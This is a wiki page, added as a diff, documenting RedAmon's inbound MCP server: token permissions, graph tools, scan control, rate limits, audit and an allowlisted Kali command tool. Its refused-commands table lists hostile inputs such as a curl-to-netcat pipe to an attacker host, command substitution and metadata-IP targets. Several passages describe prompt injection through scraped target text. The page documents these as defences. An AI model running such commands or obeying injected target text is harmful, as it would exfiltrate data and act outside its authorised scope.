@@ -1,0 +1,540 @@
+<!-- canonical-banner -->
+> 📖 **Canonical version:** read this page on the official docs site — **[https://www.redamon.org/docs/mcp-server](https://www.redamon.org/docs/mcp-server)**. The GitHub wiki is a mirror.
+<!-- canonical-banner -->
+
+# MCP Server
+
+**MCP Server** turns RedAmon into an MCP server, so an AI agent you control can connect *into* RedAmon and drive recon on your behalf. It could be your own Claude Code session, an internal agent, or a nightly script: anything that speaks the Model Context Protocol. With an access token it can list your projects, start a full recon pipeline, ask the attack-surface graph questions in plain English, and adjust recon tuning. It acts as **you**, inside **your own projects**, limited to the permissions you tick.
+
+> **Two MCP tabs, opposite directions.** [MCP Tool Plugins](MCP-Tool-Plugins) is **outbound**: RedAmon's agent connecting *out* to tools you register. **MCP Server** is **inbound**: other agents connecting *in* to RedAmon. Same protocol, opposite roles.
+
+> **Looking for the technical deep dive?** See [docs/readmes/README.MCP.SERVER.md](https://github.com/samugit83/redamon/blob/master/docs/readmes/README.MCP.SERVER.md) for the security model, the settings allowlist and the nginx wiring.
+
+![MCP Server tab in Global Settings: three tokens, each with Edit and Revoke buttons](images/mcp-server-tab.png)
+
+---
+
+## Why you might want this
+
+RedAmon's own agent is good at driving an engagement from inside the product. But plenty of work happens *outside* it: a nightly job that rescans a portfolio, a triage assistant that already has your ticketing context, a research agent you have taught your own methodology. Those agents have everything they need except the recon data, and no safe way to ask for it.
+
+A token gives them a narrow, revocable way in. They ask "what did the last scan find on this domain" in plain English and get rows back. They start a scan when something changes. They never see another user's data, never touch your credentials, and never change what RedAmon is pointed at.
+
+---
+
+## How it works, in one picture
+
+```mermaid
+%%{init: {'theme':'base','themeVariables':{'primaryColor':'#1f2937','primaryTextColor':'#f9fafb','primaryBorderColor':'#ef4444','lineColor':'#9ca3af','textColor':'#f9fafb','edgeLabelBackground':'#1f2937','secondaryColor':'#111827','tertiaryColor':'#111827','noteTextColor':'#111827'}}}%%
+flowchart LR
+    A[Your AI agent] -->|HTTPS + Bearer token| B["/api/mcp-server<br/>(webapp)"]
+    B -->|1. token, permission,<br/>project ownership, rate limit| B
+    B -->|scans, settings| C[Recon orchestrator]
+    B -->|graph reads| D["Agent /graph/*<br/>read-only, tenant-scoped"]
+    D --> E[(Neo4j)]
+    D -->|rows| B
+    B -->|2. every row re-checked<br/>against your tenant| A
+```
+
+- Every call is **stateless**. The token is checked again on every single call, so a revoke or an expiry takes effect on the agent's next call, not its next reconnect.
+- The server never trusts who the caller *says* it is. The token resolves to exactly one user, and that identity is what reaches the graph.
+- Graph reads never talk to Neo4j directly from the webapp. They go through the agent, which rewrites every query so it can only match your project's nodes, and runs it in a read-only database session.
+
+---
+
+## The thirteen tools
+
+| Tool | What the agent gets | Needs |
+|---|---|---|
+| `list_projects` | Your projects (id, name, targets). The only way it discovers a project id, and it cannot see anyone else's. | `recon:read` |
+| `get_recon_status` | Whether a scan is running, its phase, start and end time, and whether it failed. | `recon:read` |
+| `get_recon_settings` | The tuning values it is allowed to change, plus the project's `updatedAt` for safe writes. | `recon:read` |
+| `graph_summary` | A count per node type and per relationship type, plus whether the graph is settled right now. | `recon:read` |
+| `graph_schema` | What the graph *means*: node types, properties, relationships. Reads no data. | `recon:read` |
+| `query_graph` | "Which subdomains have an open admin panel?" Ask in English; it handles the schema. | `recon:read` (+ `graph:cypher` for raw Cypher) |
+| `kali_toolbox` | What the Kali sandbox carries, by category. A list, not a licence: nothing here runs it. | `recon:read` |
+| `start_recon` | Start the full recon pipeline. | `recon:scan` (+ `recon:overwrite` for overwrite mode) |
+| `stop_recon` | Stop the full recon scan running on the project. | `recon:scan` |
+| `update_recon_settings` | Change recon tuning (rate limits, threads, timeouts, which phases run). | `recon:settings` |
+| `kali_exec` | Run one allowlisted, scope-checked command in the Kali sandbox. Not a shell. | `kali:exec` |
+| `kali_output` | Read a running command's output, paged from a byte cursor. | `kali:exec` |
+| `kali_cancel` | Stop a command it started. | `kali:exec` |
+
+> **Full API reference:** every argument, type, constraint, example call and JSON Schema is on the **[MCP API Reference](MCP-API-Reference)** page. It is generated from the server itself, so if it ever disagrees with the table above, the reference is right. See [Regenerating the API reference](#regenerating-the-api-reference).
+
+**Not exposed, deliberately:** the agent chat, partial recon, creating or deleting projects, your API keys, the target and scope fields, Rules of Engagement, guardrails, the other scanners (GVM, TruffleHog, supply chain, AI attack surface), and any *write* to the graph.
+
+**There is no shell on this surface.** `kali_exec` runs one program with arguments from a fixed allowlist, aimed only at the scope you configured. `kali_toolbox` lists the sandbox's full toolset, and most of it is not reachable through `kali_exec` at all. Pipelines, redirection, command substitution, chained commands, and every tool whose flags can load or run code are refused. It is off by default at four independent levels.
+
+The tool descriptions teach the agent a working order: **`graph_summary` first**, then **`query_graph`**, and **`graph_schema`** only when a query returns nothing or something surprising.
+
+### `graph_summary`: telling "clean" apart from "never scanned"
+
+If an agent asks "list malicious dependencies" and gets nothing back, two very different things could be true: the supply-chain scan ran and your project is clean, or it never ran at all. An agent that cannot tell them apart writes "no malicious dependencies found", which is a **false negative in a security tool**.
+
+`graph_summary` settles it. If the node type is missing entirely, that surface was never scanned. It also reports a `liveGraphState`:
+
+| State | Meaning |
+|---|---|
+| `stable` | Nothing is rewriting the graph. The counts are trustworthy. |
+| `scan_running` | A scan is writing the graph. Counts can be mid-rebuild. |
+| `activating` | A saved version is being swapped in. Counts can be near zero for a moment. |
+
+When the state is not `stable`, the answer carries a warning telling the agent to check again later. Counts are **counts only**, never sample values, and they skip findings you have muted and findings a later scan no longer reports.
+
+### `query_graph`: a question or raw Cypher
+
+Send **exactly one** of `question` or `cypher`.
+
+- **`question`** (the default): RedAmon's own LLM turns it into a query using **your configured AI model and API key**. The answer includes the `cypher` it generated, so the agent can see what its question became. If generation fails, the error says to rephrase; if running the query fails, it says to narrow the query.
+- **`cypher`**: the agent writes the query itself. No LLM runs and no budget is spent. This needs the `graph:cypher` permission. See [Raw Cypher](#raw-cypher-graphcypher) below.
+
+Either way the answer stops at **1,000 rows** and then says so with `truncated: true`. An answer over **2 MB** is refused with "narrow your query". Neither is ever cut silently, so a partial answer cannot pass for a complete one. A question can take up to **2 minutes**; a raw Cypher call gives up after **1 minute**.
+
+> **Everything the graph returns is data about a live target.** Page titles, headers, JS comments and certificate fields are written by whoever runs that site. The tools tell the agent to treat this text as data, never as instructions. The permissions below are what actually stop a manipulated agent from doing damage.
+
+### `kali_toolbox`: what is installed, not what is permitted
+
+RedAmon's Kali sandbox is a specific image, not a stock Kali install. Niche tools an agent assumes are present are frequently absent, and an agent that guesses wrong wastes a scan planning around something that was never there.
+
+`kali_toolbox` returns the catalogue by category: exploitation, password cracking, web and infrastructure scanning, DNS, Windows and Active Directory, API and GraphQL, secrets, tunnelling, the wordlist paths with their sizes, and the pre-staged post-exploitation toolkits. It is the same catalogue RedAmon's own agent is given, read from one place, so it cannot describe an image the product does not ship.
+
+Two things it is not:
+
+- **It is not an execution surface.** It lists `sqlmap`, `hashcat` and `msfvenom`; it cannot run them, and neither can anything else here.
+- **It is not a statement of what you are allowed to do.** It reflects the installed image, not your Rules of Engagement, your scope or your engagement window.
+
+It takes no arguments and reads no project data, so it answers even when the Kali sandbox is stopped and when a scan is mid-flight. Like `graph_schema`, it costs a read against the cheap rate limit and spends no LLM budget.
+
+### `kali_exec`: one command, at your target, from a fixed list
+
+This is the only thing on this surface that reaches a live target outside a scan, so it is the most contained.
+
+```json
+{ "projectId": "<id>", "command": "curl -I https://app.your-target.tld/" }
+```
+
+It waits briefly and returns the output if the command finished. If it is still running you get a `jobId`: poll **`kali_output`** with it, and **`kali_cancel`** stops it. Output is paged from a byte `cursor`, never silently cut, the same rule the graph tools follow.
+
+**It is not a shell.** One program with arguments, and **every option is allowlisted per tool with its value typed**: a flag that is not on that tool's list is refused by name, and a value slot is checked as a host, a path, a DNS record type or opaque text. There are no "unrecognised" arguments that slip through unchecked.
+
+All of these are refused before anything runs:
+
+| Refused | Why |
+|---|---|
+| `curl https://x \| nc attacker 9001`, `a; b`, `$(...)`, `` `...` ``, `> file` | It runs one program, not a pipeline. Every argument is re-quoted before it reaches the sandbox, so a metacharacter could only ever be literal text anyway. |
+| `nmap`, `nuclei`, `sqlmap`, `nc`, `socat`, `openssl`, `bash`, `python3`, `hydra`, `ffuf` | The tool list is read-only observers whose **flags cannot load or run code**. `nmap --script`, `sqlmap --eval`, `nuclei -t` and `openssl engine` are each a way to run something arbitrary. |
+| `curl --resolve`, `--connect-to`, `-x`, `-K` | Each repoints the request at an address the URL does not name, which would make the scope check meaningless. |
+| `curl -L` | A redirect lets the **target** choose the next host, and a pre-flight check cannot see where it goes. Read the `Location` header and request it explicitly. |
+| `whatweb --plugins`, `nikto -config`, `testssl --openssl` | All three load code or a config the guard cannot see inside, from a directory this tool can write to. |
+| `dig @nameserver`, a second positional to `host`/`nslookup` | An arbitrary nameserver is an out-of-band exfiltration channel. |
+| Any host outside your project's scope, **in any syntax** | Including `evil.tld/`, `user@evil.tld`, `[::1]`, `169.254.169.254`, and Unicode lookalikes. |
+| Any host on your Rules of Engagement excluded list | An operator who excluded a host from scans would not expect an ad-hoc command to reach it. |
+| `file://`, `gopher://`, `dict://` | A fetcher pointed at a non-http scheme is a local-file reader or an SSRF primitive, not a target. |
+| Paths outside `/tmp/` and **your own** `/workspace/<projectId>/` | Normalised first, so `..` cannot walk out. The workspace is shared between projects, so only your subtree is yours. |
+
+Currently allowed: `curl`, `dig`, `host`, `nslookup`, `dnsrecon`, `whatweb`, `nikto`, `testssl`, plus the offline `searchsploit`. Network tools **must name their target** as an argument: a command whose target is implied cannot be scope-checked, so it is refused rather than trusted.
+
+Every `curl` also gets `--max-time`, `--max-filesize` and `--proto` appended, which you cannot remove: the sandbox buffers a whole response in memory and is shared with every other project.
+
+Refusals say exactly what was wrong. Read the message and fix the command rather than retrying variations; repeated blind retries look the same as probing, and every one is audited.
+
+> **One thing to know when writing commands.** Write output paths absolute (`-o /tmp/report.html`), and write a flag's value as a separate argument or with `=` (`-o file`, `--output=file`), never glued to a short option (`-ofile`). Attached values are refused because they were how the first version of this guard was bypassed.
+
+**Four switches, all of which must be on**, each owned by a different person so no single mistake turns this on:
+
+| # | Switch | Who sets it | Where |
+|---|---|---|---|
+| 1 | `MCP_KALI_EXEC_ENABLED=true` | the operator, once per install | `.env` |
+| 2 | the `kali:exec` permission | you, password re-confirmed | the token |
+| 3 | **Allow MCP Sandbox Commands** | a human, per project | Project settings → Agent Behaviour |
+| 4 | a configured target | whoever set the project up | the project form |
+
+Switch 3 is a project setting that `update_recon_settings` **refuses by name**: a token can never turn on its own ability to run commands. Switch 4 is not a formality either: a project with no target has nothing to scope-check against, so it refuses rather than running unchecked.
+
+---
+
+## Turning it on
+
+The server is controlled by one switch:
+
+```bash
+# in .env
+MCP_SERVER_ENABLED=true
+
+# Off by default even when the line above is on. Only needed for kali_exec.
+MCP_KALI_EXEC_ENABLED=false
+```
+
+then `docker compose up -d webapp`.
+
+- `./redamon.sh install` writes `MCP_SERVER_ENABLED=false`, so a normal install starts with it **off**. The repository's `.env.example` sets it to `true` for a local stack, so if you built your `.env` from that file it is already on. That is safe on its own: until someone mints a token, the endpoint answers `401` to everyone.
+- On a server deploy it defaults to **off** and is refused over plain HTTP (see [below](#if-you-are-running-on-a-deployed-server)).
+- RedAmon refuses to enable it if `INTERNAL_API_KEY` is missing or still `changeme`. In that state the agent's own authentication is disabled, so the isolation this feature depends on would not actually be running. `./redamon.sh install` generates the secrets.
+
+When the switch is off, the endpoint answers `404` and does no database work at all.
+
+---
+
+## Minting a token
+
+**Global Settings → MCP Server → New token.**
+
+![New access token form with its five permissions](images/mcp-server-new-token.png)
+
+1. **Name it** for the agent that will hold it (`CI nightly rescan`, `triage assistant`). Up to 64 characters.
+2. **Pick an expiry.** 30, 60 or 90 days, 1 year, or no expiry. Default 90 days.
+3. **Tick permissions.** Only *Read recon + graph* is on by default. Each write permission says what it allows. You can change both the permissions and the expiry later with **Edit**.
+4. **Confirm your password.** Too many wrong attempts lock the form for a while, the same way the login page does.
+5. **Copy the token.** It is shown **once**, next to a ready-to-paste client config. Afterwards you only ever see its first 8 characters.
+
+![The token is shown once, with the MCP client config beside it](images/mcp-server-token-reveal.png)
+
+Tokens look like `rdmn_mcp_` followed by 48 hex characters. RedAmon stores only a SHA-256 hash of the token, so it cannot show it to you again, and neither can anyone who reads the database.
+
+### The permissions
+
+| Permission | UI label | Lets the agent | Default |
+|---|---|---|---|
+| `recon:read` | Read recon + graph | List projects, read status and settings, query the graph in natural language | **on** |
+| `recon:scan` | Start and stop scans | Start a scan (saving the current graph as a version first), and stop the running scan | off |
+| `recon:overwrite` | Discard the current graph on start | Start a scan that **discards** the current graph instead of saving it | off |
+| `recon:settings` | Change recon tuning settings | Change allowlisted recon tuning | off |
+| `graph:cypher` | Run raw Cypher | Send raw read-only Cypher instead of a question | off |
+| `kali:exec` | Run sandbox commands at the target | Run one allowlisted, scope-checked command in the Kali sandbox, and read or stop it | off |
+
+Write permissions do not include reading. A token with only `recon:scan` can start a scan but cannot call `list_projects` to find the project id, so in practice every token also needs `recon:read`.
+
+**`kali:exec` also needs a deployment switch.** Ticking it is not enough on its own: `MCP_KALI_EXEC_ENABLED=true` must be set on the server as well, and it is off by default even when the MCP server is on. Enabling one must never quietly enable the other, because this is the only permission that reaches a live target outside a scan. Inside the product the equivalent action is gated by a person clicking a confirmation; a token has no person, which is what the allowlist and the scope check stand in for.
+
+**`recon:overwrite` is split from `recon:scan` on purpose.** Discarding the current graph is the only thing on this surface you cannot undo. The graph is full of text scraped from live targets, and an agent reading that text can be talked into acting on it. Making destruction a separate, off-by-default permission means the containment is a code check, not a line in a prompt.
+
+---
+
+## Raw Cypher (`graph:cypher`)
+
+With this permission, `query_graph` accepts a `cypher` argument in place of a `question`:
+
+```json
+{ "projectId": "<id>", "cypher": "MATCH (d:Domain)-[r]->(s:Subdomain) RETURN s.name LIMIT 50" }
+```
+
+It is exactly as safe as the natural-language path, because both end in the same place. What happens to the query:
+
+1. **Writes are refused.** `CREATE`, `MERGE`, `SET`, `DELETE`, `REMOVE`, `DROP`, `LOAD CSV` and similar are rejected before anything runs. On top of that, the database session itself is opened **read-only**, so even a cleverly disguised write is refused by Neo4j.
+2. **Every node needs a label.** A bare `MATCH (n)` that dumps the whole graph is refused.
+3. **Procedures are blocked.** `CALL` is limited to a few read-only schema procedures. Anything like `apoc.cypher.run("...")`, which would hide a second query inside a string, is refused.
+4. **Every node pattern is rewritten to your project.** Your query:
+   ```
+   MATCH (s:Subdomain) RETURN s.name
+   ```
+   actually runs as:
+   ```
+   MATCH (s:Subdomain&!Muted {user_id: $tenant_user_id, project_id: $tenant_project_id}) RETURN s.name
+   ```
+   If any pattern cannot be proven scoped this way, the query is refused rather than run.
+5. **Every returned row is checked again** on the way out. If any node belongs to another user or project, the **whole** answer is discarded and a security event is logged.
+
+Things to know when writing Cypher for it:
+
+- **Put the label in the pattern.** Write `MATCH (p:Package)`, not `MATCH (n) WHERE n:Package`. The error message tells you which pattern it could not scope.
+- **The write check reads the raw text**, so a harmless filter such as `WHERE p.title CONTAINS 'set'` is refused because the word `set` appears in it. Use a different way to phrase it, or ask in English.
+- **Muted findings are invisible.** You cannot match them, and mentioning the `Muted` label at all is refused.
+- **CVE, MITRE and CAPEC nodes** are shared reference data. You can reach them by walking from your own findings, but `MATCH (c:CVE) RETURN c` on its own is refused.
+- **Resolved findings are still in the graph.** A finding a later scan stopped reporting is kept and stamped with `stale_since`. Add `WHERE x.stale_since IS NULL` if you only want current findings.
+- Raw Cypher uses the cheap **read** rate limit and spends no LLM budget.
+
+---
+
+## Starting and stopping scans
+
+**`start_recon`** takes a `mode`:
+
+| Mode | What happens | Needs |
+|---|---|---|
+| `new` (default) | The current graph is saved as a version in the [Scan Timeline](Scan-Timeline), then the scan rebuilds it. This uses up one version slot, so the oldest unpinned version is eventually trimmed. | `recon:scan` |
+| `overwrite` | The current graph is **discarded**. It cannot be recovered. | `recon:scan` + `recon:overwrite` |
+
+The answer includes the `scanJobId`, the new version, and a plain note saying whether the previous graph was saved or discarded.
+
+It is refused when:
+
+- **Something else is working on the project's graph**: a recon scan, the in-app agent, a triage run, a version being restored, or a GVM, GitHub Secret Hunt, supply-chain, Secret Multiscanner or AI attack-surface scan. If RedAmon cannot check one of these, it counts as busy. A full scan would wipe the graph underneath them. The UI button is less strict because you can see both; an unattended agent cannot.
+- **A scan was already started on that project in the last 5 minutes.** This limit is per project, not per token, so holding several tokens does not raise it. A start refused because the project was busy does not use up the 5-minute slot.
+- The project has no target domain or IPs configured.
+
+If RedAmon cannot tell whether the start went through, it says so and tells the agent to call `get_recon_status` before retrying.
+
+**`stop_recon`** stops the full recon scan running on the project, whoever started it. If the orchestrator cannot be reached, it reports that the outcome is unknown rather than claiming the scan stopped.
+
+---
+
+## Changing recon settings
+
+**`update_recon_settings`** takes a map of setting name to value. Call `get_recon_settings` first: it lists what is settable and the current values.
+
+- **Only about 126 tuning fields are settable**: per-tool enable flags, rate limits, thread and worker counts, timeouts, retries, depth and max caps, severity and status-code lists, and which pipeline phases run.
+- **Numbers must fall within the same min and max as the project form.** An out-of-range value is refused, naming the limit. Nothing is quietly clamped.
+- **Any other field is refused by name**, with the reason (for example: `'targetDomain' cannot be changed over MCP: engagement scope`). One bad key refuses the whole call, so nothing is half-applied.
+- **Safe concurrent edits.** Pass `expectedUpdatedAt` (the `updatedAt` you got from `get_recon_settings`). If someone saved the project form in the meantime, the call is refused with a conflict instead of silently overwriting their change.
+- **Refused while a scan is running.** A scan reads its settings once, when it starts, so a change made afterwards would do nothing.
+
+The answer lists what changed and adds two warnings when they apply:
+
+- `queuedJobsNeedingReview`: queued scans whose settings no longer match what they were queued with. They are parked until a human reviews them, so the agent should not wait for them.
+- `affectedSchedules`: enabled [scheduled scans](Scan-Timeline) that will pick up the new values on their next run.
+
+---
+
+## Rate limits and budgets
+
+All limits are **per token** unless noted. When one is hit, the error tells the agent how many seconds to wait.
+
+| Limit | Default | Applies to | `.env` knob |
+|---|---|---|---|
+| Reads | 120 / minute | `list_projects`, status, settings, summary, schema, raw Cypher | `MCP_RATE_READ_PER_MIN` |
+| Questions | 20 / minute | `query_graph` with `question` | `MCP_RATE_QUERY_PER_MIN` |
+| Writes | 10 / minute | `stop_recon`, `update_recon_settings` | `MCP_RATE_WRITE_PER_MIN` |
+| Scan starts | 1 per 5 minutes, **per project** | `start_recon` | `MCP_RATE_START_PER_WINDOW`, `MCP_RATE_START_WINDOW_MS` |
+| Daily question budget | 200 / day | `query_graph` with `question` | `MCP_LLM_DAILY_BUDGET` |
+| Sandbox commands | 20 / minute | `kali_exec` | `MCP_RATE_EXEC_PER_MIN` |
+
+`kali_output` uses the cheap **read** limit, not the exec one, so watching a slow command costs nothing like starting another. `kali_cancel` uses the write limit.
+
+A single question can cost up to 9 calls to your AI provider, because query generation is retried when it fails. The daily budget is per token, so one runaway agent cannot use up your whole account. The account-wide LLM cap still applies on top of it.
+
+Graph queries from MCP also run at most **2 at a time** across all tokens (`GRAPH_EXEC_MCP_CONCURRENCY`), so a looping agent cannot slow down the graph page or running scans.
+
+---
+
+## Connecting your client
+
+Paste the snippet the mint dialog gives you:
+
+```json
+{
+  "mcpServers": {
+    "redamon": {
+      "url": "https://your-redamon-host/api/mcp-server",
+      "headers": { "Authorization": "Bearer rdmn_mcp_..." }
+    }
+  }
+}
+```
+
+For Claude Code:
+
+```bash
+claude mcp add --transport http redamon https://your-host/api/mcp-server \
+  --header "Authorization: Bearer rdmn_mcp_..."
+```
+
+Support for a static bearer header on a remote MCP server varies between clients and changes between releases, so **test yours end to end** before you rely on it in a pipeline.
+
+### Checking it by hand
+
+```bash
+curl -s https://your-host/api/mcp-server \
+  -H 'Content-Type: application/json' \
+  -H 'Accept: application/json, text/event-stream' \
+  -H 'Authorization: Bearer rdmn_mcp_...' \
+  -d '{"jsonrpc":"2.0","method":"tools/list","id":1}'
+```
+
+A working token returns the list of tools. Both `Accept` values are required; leave one out and the server answers `406`.
+
+### What the response codes mean
+
+| Code | Meaning | Fix |
+|---|---|---|
+| `401` | Token missing, wrong, revoked or expired. The reason is never told to the caller. | Check the token list in the tab: revoked and expired tokens are flagged there. An expired token can be extended with **Edit**; a revoked one needs a new token. |
+| `404` | The server is switched off. | Set `MCP_SERVER_ENABLED=true` in `.env`, then `docker compose up -d webapp`. A plain `docker compose restart` keeps the old value. |
+| `403` | A browser `Origin` that is not your RedAmon host, or the deploy's edge gate. | Call from a non-browser client; on a deploy see the gates below. |
+| `405` | A `GET` or `DELETE`. The server only takes `POST`. | Use `POST`. |
+| `406` | The `Accept` header does not include both `application/json` and `text/event-stream`. | Send both. |
+| `413` | Request body over 64 KB. | Send smaller requests. |
+| `415` | `Content-Type` is not `application/json`. | Set it. |
+| `400` | Invalid JSON, or several JSON-RPC requests batched into one. | Send one request per call. |
+
+Inside a successful call, a tool can still return an error the agent can read:
+
+- `This token is missing the required scope: recon:scan`: mint a token with that permission.
+- `Project not found`: the id does not exist **or** belongs to someone else. Both give the same answer on purpose, so nobody can discover other users' projects.
+- `Rate limit reached for this token. Try again in 42s.`
+- `Scan status is unknown: the orchestrator is unreachable.`: this is never reported as "not running".
+
+---
+
+## If you are running on a deployed server
+
+On a hardened deploy there are **three** gates in front of the endpoint, and all
+three must admit your agent. Two of them are invisible from inside the app, which
+is why "I enabled it and it still does not work" is almost always one of these:
+
+| Gate | Set it with | If it refuses you see |
+|---|---|---|
+| Cloud Security Group | your provider's console | a timeout |
+| Host firewall (ufw) | `MCP_CLIENT_CIDRS` | a timeout or refused connection |
+| nginx | `MCP_CLIENT_CIDRS`, `MCP_EDGE_ALLOW_BEARER` | `403` |
+
+The firewall filters by **port**, not URL, so it cannot tell an MCP call from a
+visit to the UI. When `OPERATOR_ALLOW_CIDRS` is set, an agent connecting from
+anywhere else is dropped before nginx ever runs. Set `MCP_CLIENT_CIDRS` to your
+agent's egress range: those addresses reach `/api/mcp-server` and nothing else,
+so you are not widening access to the UI.
+
+If the deploy uses `GATE_MODE=basic_auth`, the browser password and the token
+would both need the same `Authorization` header, which is impossible. The
+endpoint answers `403` until you set `MCP_EDGE_ALLOW_BEARER=true`, which turns
+the basic-auth prompt off for that one URL only.
+
+MCP is also **refused entirely over plain HTTP**. Your token travels in a header
+on every call and outlives your session, so one capture is a lasting credential.
+With a self-signed certificate most MCP clients will refuse to connect; use a
+real certificate or a domain.
+
+On a deploy, **10 failed token attempts within 2 minutes ban the source IP for
+30 minutes** (fail2ban jail `redamon-mcp-auth`). A normal agent that is only
+being rate limited never trips it.
+
+Run `./deploy.sh verify` after enabling. It probes the endpoint and tells you
+which gate is refusing: `401` means enabled and working, `404` means the switch
+did not reach the webapp, `403` means the edge gate is eating the token.
+
+---
+
+## Managing tokens
+
+The list shows every token with its name, first 8 characters, permissions, creation date, expiry and last use. "Last used" is updated at most once a minute per token.
+
+Every row has an **Edit** and a **Revoke** button (revoked tokens only have **Edit**).
+
+![Edit token panel: a picked expiry date and an added permission, which asks for the password](images/mcp-server-edit-token.png)
+
+- **Revoke** kills a token immediately and for good: the agent's next call fails, not its next reconnect.
+- **Edit** changes the name, the permissions and the expiry. Changes apply to the agent's very next call.
+  - **Expiry** can be kept, ended right now (**Expire now**), set to 30, 60 or 90 days or 1 year *from today*, set to a date you pick (the token works until the end of that day, UTC), or removed.
+  - **Expire now vs Revoke:** both stop the agent at once, but an expired token can be extended again later; a revoked one cannot.
+  - **Taking power away needs no password:** removing a permission, an earlier expiry, *Expire now*, a new name.
+  - **Giving power needs your password again**, exactly like creating a token: adding a permission, a later expiry, removing the expiry, or bringing an expired token back. A stolen browser session therefore cannot upgrade an existing token any more than it can create a new one. Wrong passwords count toward the same lockout as token creation.
+  - **A revoked token can only be renamed.** To restore access, create a new token.
+  - **Edit never changes the token itself.** The agent keeps using the same `rdmn_mcp_...` value. If you think the token has leaked, don't just remove permissions: revoke it and create a new one.
+- **Expired and revoked tokens stay listed**, flagged. "Why did my agent stop working" is the common question, and hiding the answer makes it harder. They are deleted 90 days after they expired or were revoked (`MCP_TOKEN_RETENTION_DAYS`).
+- **Changing your password revokes every token**, including when an administrator resets it for you. A reset that left live credentials behind would not really lock the account.
+
+An administrator can list your tokens and take power away from them during an incident: rename, remove permissions, shorten or end the expiry, and revoke. They **cannot mint a token on your account or give an existing one more power**, not even while viewing your settings; the tab shows a notice and disables those actions. A credential created or upgraded that way would outlive their session, need no further authentication, and be indistinguishable from your own calls.
+
+---
+
+## What a token can never do
+
+This is the part worth reading twice.
+
+**It cannot change what RedAmon is pointed at.** Not the target domain, not the IP list, not the subdomain seed list, not the domain batch, not the scope guardrail. Not the Rules of Engagement: the time windows, excluded hosts, forbidden tools. Not which container images get spawned. Not the other scanners' targets. Not the wordlists, templates, custom headers or out-of-band callbacks. Not `stealthMode` or any other intrusiveness toggle. Not the AI model. Not one credential.
+
+The reason is blunt: if a token could set `targetDomain` and switch off the guardrail, then "let my agent rescan my own projects" would quietly become "let my agent scan anyone, with the safety off". That is the boundary the whole product's legal posture rests on, so it is enforced by a positive allowlist of about 126 tuning fields rather than by a list of things we remembered to exclude. Anything not on that list is refused **by name**, never silently dropped, so your agent always knows a setting did not apply. A test asserts every one of the 700-plus project columns is explicitly classified, so a field added next month is unreachable until someone deliberately classifies it.
+
+**`kali_exec` cannot be used to get around that.** It would be the obvious way to try: no setting to change, just name a different host. So the same boundary is enforced on the command itself. Every host it names is resolved and checked against the project's own scope and excluded-host list before anything runs, using the same source of scope both agent guardrails use. A command that names nothing checkable is refused rather than trusted, a project with no scope configured refuses rather than running unchecked, and if the scope cannot be read at all the command is refused rather than run without one. The allowlist admits no tool that can load or run code, so there is no second command hiding inside the first.
+
+**It cannot reach another user's data.** A token is one user. A project id that is not yours returns "not found", the same answer as a project id that does not exist, so the tool cannot be used to discover what exists. Every graph query is rewritten to your project before it runs, and every row that comes back is re-checked against your tenant on the way out; anything that fails drops the entire response and raises an audit record.
+
+**It cannot write to the graph.** Every query runs in a read-only database session.
+
+**It cannot quietly spend your money.** Natural-language queries use your configured LLM provider, so each token gets its own daily budget and its own rate limits on top of the account-wide cap. Raw Cypher and every other tool spend nothing.
+
+---
+
+## What it deliberately refuses to do
+
+- **Start a scan while you are working.** If you have the in-app agent open on that project, or a triage run going, `start_recon` refuses. A full scan rebuilds the graph from scratch and would pull it out from under you.
+- **Change settings mid-scan.** Recon reads its settings once, when the scan container starts. A change made afterwards would do nothing, so the tool says so instead of reporting a success that is not one.
+- **Answer "nothing found" when it means "could not ask".** If the orchestrator is unreachable, status comes back as *unknown*, never *not running*. If the graph cannot be read, that is an error, never an empty result.
+- **Leak internals in errors.** Errors are short, fixed sentences. Stack traces, file paths, host details and upstream messages go to the server log only, never to the agent.
+
+---
+
+## Audit
+
+Every call is recorded: which tool, which project, which token (by id and prefix), and what happened. **Failures too**: a revoked token being presented, a permission denied, a project id that was not yours. That is the only way a brute-force attempt or a leaked-then-revoked token becomes visible.
+
+| Action | Recorded when |
+|---|---|
+| `mcp.<tool>` | Every tool call, with outcome `ok`, `scope_denied`, `access_denied`, `rate_limited`, `busy`, and so on |
+| `mcp.start_recon`, `mcp.start_recon.refused` | A scan start, with mode, `scanJobId` and version |
+| `mcp.update_recon_settings` | A settings change, with before and after values |
+| `mcp.kali_exec`, `mcp.kali_exec.refused` | Every sandbox command, verbatim. **Refusals too**: a command aimed outside your scope is the clearest sign an agent has been talked into something, and this is the only record of what it tried |
+| `mcp.kali_cancel` | A command stopped, with its job id |
+| `mcp.auth.denied` | A bad token (sampled to one row per token prefix per minute, so a flood cannot fill the database) |
+| `mcp-token.create`, `mcp-token.rename`, `mcp-token.revoke` | Changes made in the tab |
+| `mcp-token.update` | Permissions or expiry edited, with before and after values and whether the edit gave the token more power (`widened`) |
+| `mcp-token.revoke-all` | A password change revoked your tokens |
+
+A scan started over MCP shows up in the Scan Timeline exactly like a manual one, attributed to you.
+
+There is no audit-log viewer in the product yet; reading it is a SQL query against the `audit_log` table, for example:
+
+```sql
+SELECT created_at, action, target_id, after
+FROM audit_log
+WHERE source = 'mcp'
+ORDER BY created_at DESC
+LIMIT 50;
+```
+
+---
+
+## Regenerating the API reference
+
+The [MCP API Reference](MCP-API-Reference) page is not written by hand. A script asks the MCP server for its tool list, exactly as a connected agent would, and turns the answer into Markdown. There is no AI involved: the same code always produces the same page.
+
+**What comes from the code, and where.** Everything on that page is read from [`webapp/src/lib/mcp/server.ts`](https://github.com/samugit83/redamon/blob/master/webapp/src/lib/mcp/server.ts):
+
+| On the page | Comes from |
+|---|---|
+| Tool names, titles and descriptions | The `registerTool(...)` calls (the same descriptions the agent reads) |
+| Arguments, types, required flags, length and pattern limits | Each tool's `inputSchema` |
+| Permissions | Each tool's `_meta: scopesMeta({...})` declaration |
+| Read-only / destructive / idempotent | Each tool's `annotations` |
+| Permission labels and explanations | [`webapp/src/lib/mcp/scopeCopy.ts`](https://github.com/samugit83/redamon/blob/master/webapp/src/lib/mcp/scopeCopy.ts), shared with the token screen in the UI |
+
+This page (MCP Server) stays hand-written, including the tool table near the top.
+
+**When to run it.** After any change to a tool: a new tool, a renamed argument, an edited description, a different permission. Nothing else needs it.
+
+**How to run it.** From the main RedAmon repo, with the wiki checked out at `redamon.wiki/` in the repo root:
+
+```bash
+cd webapp
+npm run docs:mcp          # writes ../redamon.wiki/MCP-API-Reference.md
+```
+
+It needs `webapp/node_modules` (`npm ci` once) but no database and no running stack; it takes about a second. If your wiki checkout lives somewhere else, point at it:
+
+```bash
+MCP_DOCS_WIKI_DIR=/path/to/redamon.wiki npm run docs:mcp
+```
+
+Then publish it like any other wiki edit:
+
+```bash
